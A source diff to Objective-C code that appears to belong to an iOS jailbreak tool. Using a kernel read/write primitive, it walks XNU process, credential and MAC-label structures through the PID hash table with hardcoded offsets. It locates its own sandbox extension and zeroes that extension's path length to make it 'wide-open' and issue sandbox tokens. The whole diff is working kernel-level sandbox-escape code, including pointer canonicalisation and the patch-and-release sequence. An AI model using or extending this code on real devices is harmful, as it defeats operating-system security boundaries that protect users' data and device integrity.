@@ -1,4 +1,5 @@
 #import "sandbox_token.h"
+#import "krw_private.h"
 
 #import <dirent.h>
 #import <errno.h>
@@ -16,11 +17,27 @@ extern int sandbox_extension_release(int64_t handle);
 
 static const char *const kReadWriteClass = "com.apple.app-sandbox.read-write";
 
-// Sandbox kext layout (com.apple.security.sandbox, iOS 27.0 - 27.2.1):
-//   sandbox + 0x10            extension set
-//   set + 8 * (0..8)          class buckets (djb2(class) % 9)
-//   class node  {next, extension list, class name}
-//   extension   +0x00 next, +0x36 type (0 = file), +0x40 path, +0x48 length
+// XNU iOS 27 object graph:
+//   pid hash bucket -> proc (+0xa0 pid hash link)
+//   proc + 0x60  p_pid
+//   proc + 0x18  p_proc_ro
+//   proc_ro + 0x08  pr_task
+//   proc_ro + 0x30  p_ucred
+//   ucred + 0x78    cr_label
+//   label + 0x10    l_perpolicy[1] (sandbox)
+//   sandbox + 0x10  extension set
+//   sandbox kext layout:
+//     set + 8 * (0..8)        class buckets (djb2(class) % 9)
+//     class node {next, extension list, class name}
+//     extension + 0x00 next, +0x36 type (0 = file), +0x40 path, +0x48 length
+static const uint64_t kPointerTagMask = UINT64_C(0x0f00000000000000);
+static const uint32_t kProcPidOffset = 0x60;
+static const uint32_t kProcPidHashLinkOffset = 0xa0;
+static const uint32_t kProcROOffset = 0x18;
+static const uint32_t kProcROTaskOffset = 0x08;
+static const uint32_t kProcROUcredOffset = 0x30;
+static const uint32_t kCredLabelOffset = 0x78;
+static const uint32_t kLabelSandboxOffset = 0x10;
 static const uint64_t kSandboxExtensionSetOffset = 0x10;
 static const unsigned kExtensionBucketCount = 9;
 static const uint64_t kClassNodeListOffset = 0x08;
@@ -40,6 +57,7 @@ typedef struct {
     krw_log_block_t logger;
     NSString *failure;
     unsigned reads;
+    uint32_t kernelVABits;
 } SandboxWalk;
 
 static void Log(SandboxWalk *walk, NSString *format, ...) NS_FORMAT_FUNCTION(2, 3);
@@ -63,22 +81,33 @@ static BOOL Fail(SandboxWalk *walk, NSString *format, ...) {
     return NO;
 }
 
-// Use the CPU's address-width/tag configuration, not a fixed PAC bit mask.
-static uint64_t Strip(uint64_t pointer) {
-    register uint64_t address __asm__("x0") = pointer;
-    __asm__(".long 0xdac147e0" : "+r"(address)); // XPACD X0, also in arm64 builds.
-    return address;
+static uint64_t Canonicalize(uint64_t value, uint32_t bits) {
+    if (bits != 39 && bits != 42) return 0;
+    uint64_t mask = (UINT64_C(1) << bits) - 1;
+    uint64_t sign = UINT64_C(1) << (bits - 1);
+    value &= mask;
+    if (value & sign) value |= ~mask;
+    return value;
 }
 
-static BOOL IsKernelPointer(uint64_t pointer) {
-    uint64_t untagged = pointer | 0x0f00000000000000ULL;
-    return untagged >= 0xfffffe0000000000ULL &&
-        untagged < 0xfffffffffffff000ULL;
+static uint64_t PointerForAccess(uint64_t raw, uint32_t bits) {
+    uint64_t canonical = Canonicalize(raw, bits);
+    return bits == 42 ?
+        (canonical & ~kPointerTagMask) | (raw & kPointerTagMask) : canonical;
+}
+
+static BOOL IsKernelPointer(uint64_t value, uint32_t bits) {
+    uint64_t canonical = Canonicalize(value, bits);
+    if (!canonical) return NO;
+    uint64_t top = canonical >> 32;
+    return bits == 39 ?
+        top >= UINT64_C(0xffffffc0) && top <= UINT64_C(0xfffffff0) :
+        top >= UINT64_C(0xfffffc00) && top <= UINT64_C(0xfffffeff);
 }
 
 static BOOL Read(SandboxWalk *walk, uint64_t address, void *out, size_t size,
                  const char *what) {
-    if (!IsKernelPointer(address)) {
+    if (!address || !IsKernelPointer(address, walk->kernelVABits)) {
         return Fail(walk, @"%s: 0x%llx is not a kernel address", what, address);
     }
     ++walk->reads;
@@ -93,28 +122,114 @@ static BOOL ReadPointer(SandboxWalk *walk, uint64_t address, uint64_t *out,
                         const char *what) {
     uint64_t raw = 0;
     if (!Read(walk, address, &raw, sizeof raw, what)) return NO;
-    *out = Strip(raw);
+    uint64_t pointer = PointerForAccess(raw, walk->kernelVABits);
+    if (!IsKernelPointer(pointer, walk->kernelVABits)) {
+        return Fail(walk, @"%s: invalid pointer 0x%016llx", what, raw);
+    }
+    *out = pointer;
     return YES;
 }
 
-// proc of this process, by walking allproc (newest first).
-static BOOL FindSelfProc(SandboxWalk *walk, const KRWProcessLayout *layout,
-                         uint64_t slide, uint64_t *procOut) {
-    uint64_t proc = 0;
-    if (!ReadPointer(walk, layout->allproc + slide, &proc, "allproc")) return NO;
-    const int32_t self = getpid();
-    for (unsigned i = 0; proc && i < kMaximumListLength; ++i) {
-        int32_t pid = -1;
-        if (!Read(walk, proc + layout->procPidOffset, &pid, sizeof pid,
-                  "p_pid")) return NO;
-        if (pid == self) {
-            *procOut = proc;
-            Log(walk, @"proc 0x%llx pid %d (entry %u of allproc)", proc, pid, i);
-            return YES;
-        }
-        if (!ReadPointer(walk, proc, &proc, "p_list.le_next")) return NO;
+static uint32_t PIDHash(uint32_t pid) {
+    pid ^= pid >> 16;
+    pid *= UINT32_C(0x7feb352d);
+    pid ^= pid >> 15;
+    pid *= UINT32_C(0x846ca68b);
+    pid ^= pid >> 16;
+    return pid;
+}
+
+static BOOL ResolveProcess(SandboxWalk *walk, KRWProcessInfo *info) {
+    if (info) memset(info, 0, sizeof(*info));
+    KRWInfo krwInfo = krw_info();
+    if (!krw_is_ready() || krwInfo.kernelBase == 0) {
+        return Fail(walk, @"kernel read/write is unavailable");
     }
-    return Fail(walk, @"pid %d is not on allproc", self);
+    uint32_t bits = (krwInfo.kernelBase >> 40) == 0xffffff ? 39 : 42;
+    walk->kernelVABits = bits;
+
+    uint64_t descriptorAddress = 0;
+    int status = krw_pid_hash_descriptor(&descriptorAddress);
+    if (status != KRWStatusOK || descriptorAddress == 0) {
+        return Fail(walk, @"PID-hash descriptor unavailable: %@",
+                    krw_last_error());
+    }
+    uint64_t descriptor = 0;
+    if (!Read(walk, descriptorAddress, &descriptor, sizeof descriptor,
+              "pid hash descriptor")) return NO;
+    unsigned shift = (unsigned)((descriptor >> 48) & 0x3f);
+    if (shift < 32 || shift > 63) {
+        return Fail(walk, @"PID-hash descriptor has invalid shift %u", shift);
+    }
+    uint64_t mask = UINT64_MAX >> shift;
+    if (mask < 7 || mask > UINT32_MAX || (mask & (mask + 1)) != 0) {
+        return Fail(walk, @"PID-hash descriptor has invalid mask 0x%llx", mask);
+    }
+    uint64_t table = PointerForAccess(descriptor, bits);
+    if (!IsKernelPointer(table, bits)) {
+        return Fail(walk, @"PID-hash table address 0x%016llx is invalid",
+                    table);
+    }
+    uint64_t index =
+        (uint64_t)(PIDHash((uint32_t)getpid()) & (uint32_t)mask);
+    uint64_t rawLink = 0;
+    if (!Read(walk, table + index * sizeof(uint64_t), &rawLink,
+              sizeof rawLink, "pid hash bucket")) return NO;
+    uint64_t proc = 0;
+    for (unsigned chain = 0; chain < 24 && rawLink; ++chain) {
+        uint64_t link = PointerForAccess(rawLink, bits);
+        if (!IsKernelPointer(link, bits) || link < kProcPidHashLinkOffset) {
+            return Fail(walk, @"PID-hash chain pointer 0x%016llx is invalid",
+                        link);
+        }
+        uint64_t candidate = link - kProcPidHashLinkOffset;
+        uint32_t pid = UINT32_MAX;
+        if (!Read(walk, candidate + kProcPidOffset, &pid, sizeof pid,
+                  "candidate pid")) return NO;
+        if (pid == (uint32_t)getpid()) {
+            proc = candidate;
+            break;
+        }
+        if (!Read(walk, link, &rawLink, sizeof rawLink, "pid hash next")) {
+            return NO;
+        }
+    }
+    if (!proc) {
+        return Fail(walk, @"pid %d is absent from its kernel hash bucket",
+                    getpid());
+    }
+
+    uint64_t procRO = 0, task = 0, ucred = 0, label = 0, sandbox = 0;
+    if (!ReadPointer(walk, proc + kProcROOffset, &procRO, "proc_ro") ||
+        !ReadPointer(walk, procRO + kProcROTaskOffset, &task, "task") ||
+        !ReadPointer(walk, procRO + kProcROUcredOffset, &ucred, "ucred") ||
+        !ReadPointer(walk, ucred + kCredLabelOffset, &label, "cr_label") ||
+        !ReadPointer(walk, label + kLabelSandboxOffset, &sandbox,
+                     "sandbox slot")) {
+        return NO;
+    }
+    Log(walk,
+        @"proc 0x%llx pid %d -> proc_ro 0x%llx -> task 0x%llx ucred 0x%llx "
+         "label 0x%llx sandbox 0x%llx",
+        proc, getpid(), procRO, task, ucred, label, sandbox);
+    if (info) {
+        info->kernelVABits = bits;
+        info->proc = proc;
+        info->procRO = procRO;
+        info->task = task;
+        info->ucred = ucred;
+        info->label = label;
+        info->sandbox = sandbox;
+    }
+    return YES;
+}
+
+BOOL krw_resolve_self_process(KRWProcessInfo *info,
+                              krw_log_block_t logger, NSString **failure) {
+    SandboxWalk walk = {.logger = logger};
+    BOOL resolved = ResolveProcess(&walk, info);
+    if (failure) *failure = walk.failure;
+    return resolved;
 }
 
 // The consumed extension for `path`: a file extension whose stored path has
@@ -140,8 +255,10 @@ static BOOL FindExtension(SandboxWalk *walk, uint64_t set, const char *path,
                           sizeof fields, "extension path")) return NO;
                 if (type == 0 && fields[1] == wanted) {
                     char stored[PATH_MAX] = {0};
-                    uint64_t storedPath = Strip(fields[0]);
+                    uint64_t storedPath =
+                        PointerForAccess(fields[0], walk->kernelVABits);
                     if (wanted < sizeof stored &&
+                        IsKernelPointer(storedPath, walk->kernelVABits) &&
                         Read(walk, storedPath, stored, (size_t)wanted,
                              "extension path bytes") &&
                         !memcmp(stored, path, (size_t)wanted)) {
@@ -161,21 +278,17 @@ static BOOL FindExtension(SandboxWalk *walk, uint64_t set, const char *path,
     return Fail(walk, @"own container extension not found in the set");
 }
 
-// Clear the extension's path length with the zero carrier only.
-//
-// The unsigned-max carrier must not be used on this record: it treats
-// target-0x1f0 as an object and reads fields of it, which lands in a
-// neighbouring heap allocation with a different MTE tag and faults. The zero
-// carrier touches exactly the eight target bytes. The original length is
-// therefore never written back; releasing the extension handle afterwards
-// makes the kernel unlink and free the whole record instead.
+// Clear the extension's path length. A zero-only exact store is safe on the
+// tagged heap allocation; releasing the handle afterwards frees the record.
 static BOOL ClearLength(SandboxWalk *walk, uint64_t extension) {
     const uint64_t address = extension + kExtensionLengthOffset;
-    if (krw_kzero64(address) != KRWStatusOK) {
+    if (krw_kwrite64_exact(address, 0) != KRWStatusOK) {
         return Fail(walk, @"length clear failed: %@", krw_last_error());
     }
     uint64_t check = ~0ULL;
-    if (!Read(walk, address, &check, sizeof check, "length readback")) return NO;
+    if (!Read(walk, address, &check, sizeof check, "length readback")) {
+        return NO;
+    }
     if (check != 0) {
         return Fail(walk, @"length readback 0x%llx after clear", check);
     }
@@ -189,14 +302,6 @@ NSDictionary<NSString *, NSString *> *krw_sandbox_issue_tokens(
     NSMutableDictionary<NSString *, NSString *> *tokens =
         [NSMutableDictionary dictionary];
     const uint64_t start = mach_absolute_time();
-
-    KRWProcessLayout layout = {0};
-    KRWInfo info = krw_info();
-    if (!krw_is_ready() || !krw_process_layout(&layout)) {
-        Fail(walk, @"kernel read/write or the process layout is unavailable");
-        if (failure) *failure = walk->failure;
-        return nil;
-    }
 
     // 1. An ordinary extension for a directory this process already owns.
     char resolved[PATH_MAX];
@@ -221,35 +326,15 @@ NSDictionary<NSString *, NSString *> *krw_sandbox_issue_tokens(
     }
     Log(walk, @"own extension consumed for %s (handle %lld)", ownPath, handle);
 
-    // 2. Fast kernel I/O for the walk.
-    BOOL openedSession = NO;
-    if (info.bulkReadWindowSize != 0 &&
-        krw_kread_bulk_session_begin() == KRWStatusOK) {
-        openedSession = YES;
-    }
-
-    uint64_t proc = 0, ro = 0, backref = 0, cred = 0, label = 0, sandbox = 0;
+    // 2. Walk the live kernel graph to the consumed extension.
+    KRWProcessInfo process = {0};
     uint64_t set = 0, extension = 0;
     BOOL patched = NO;
-    BOOL located =
-        FindSelfProc(walk, &layout, info.kernelSlide, &proc) &&
-        ReadPointer(walk, proc + layout.procROOffset, &ro, "p_proc_ro") &&
-        ReadPointer(walk, ro, &backref, "proc_ro backref");
-    if (located && (backref | 0x0f00000000000000ULL) !=
-            (proc | 0x0f00000000000000ULL)) {
-        located = Fail(walk, @"proc_ro backref 0x%llx != proc 0x%llx", backref,
-                       proc);
-    }
-    located = located &&
-        ReadPointer(walk, ro + layout.procROCredOffset, &cred, "p_ucred") &&
-        ReadPointer(walk, cred + layout.credLabelOffset, &label, "cr_label") &&
-        ReadPointer(walk, label + layout.labelSandboxOffset, &sandbox,
-                    "sandbox slot") &&
-        ReadPointer(walk, sandbox + kSandboxExtensionSetOffset, &set,
+    BOOL located = ResolveProcess(walk, &process) &&
+        ReadPointer(walk, process.sandbox + kSandboxExtensionSetOffset, &set,
                     "extension set");
     if (located) {
-        Log(walk, @"proc_ro 0x%llx ucred 0x%llx label 0x%llx sandbox 0x%llx set 0x%llx",
-            ro, cred, label, sandbox, set);
+        Log(walk, @"extension set 0x%llx", set);
         located = FindExtension(walk, set, ownPath, &extension);
     }
 
@@ -288,7 +373,6 @@ NSDictionary<NSString *, NSString *> *krw_sandbox_issue_tokens(
 
     // 4. Releasing the handle frees the (now wide-open) record, so nothing
     //    of the patch outlives this call.
-    if (openedSession) krw_kread_bulk_session_end();
     int released = sandbox_extension_release(handle);
     Log(walk, @"own extension released=%d patched=%d", released == 0, patched);
 
